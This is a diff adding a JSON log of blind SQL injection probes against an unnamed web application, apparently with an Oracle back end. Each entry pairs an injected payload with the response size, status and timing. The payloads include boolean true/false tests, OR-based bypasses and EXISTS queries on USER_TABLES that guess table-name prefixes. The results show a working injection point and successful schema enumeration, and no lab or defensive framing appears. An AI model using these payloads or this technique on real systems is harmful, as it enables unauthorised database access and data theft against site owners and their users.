@@ -1,0 +1,68 @@
+{
+ "generatedAt": "2026-12-21T15:56:38Z",
+ "cases": [
+  {
+   "payload": "100682474' AND (1=1)--",
+   "bytes": 107,
+   "status": 200,
+   "ok": true,
+   "card": false,
+   "sec": 0.771,
+   "name": "index_true"
+  },
+  {
+   "payload": "100682474' AND (1=0)--",
+   "bytes": 153,
+   "status": 200,
+   "ok": false,
+   "card": false,
+   "sec": 0.197,
+   "name": "index_false"
+  },
+  {
+   "payload": "100682474' AND (EXISTS(SELECT 1 FROM USER_TABLES WHERE INSTR(TABLE_NAME,'DECL')=1))--",
+   "bytes": 107,
+   "status": 200,
+   "ok": true,
+   "card": false,
+   "sec": 0.234,
+   "name": "index_dict_true"
+  },
+  {
+   "payload": "100682474' AND (EXISTS(SELECT 1 FROM USER_TABLES WHERE INSTR(TABLE_NAME,'ZZZZ')=1))--",
+   "bytes": 153,
+   "status": 200,
+   "ok": false,
+   "card": false,
+   "sec": 0.242,
+   "name": "index_dict_false"
+  },
+  {
+   "payload": "x'OR (1=1)--",
+   "bytes": 107,
+   "status": 200,
+   "ok": true,
+   "card": false,
+   "sec": 1.026,
+   "name": "or_true"
+  },
+  {
+   "payload": "x'OR (1=1) AND UNP='100682474'",
+   "bytes": 153,
+   "status": 200,
+   "ok": false,
+   "card": false,
+   "sec": 0.195,
+   "name": "or_anchor_true"
+  },
+  {
+   "payload": "x'OR (1=0) AND UNP='100682474'",
+   "bytes": 153,
+   "status": 200,
+   "ok": false,
+   "card": false,
+   "sec": 0.195,
+   "name": "or_anchor_false"
+  }
+ ]
+}
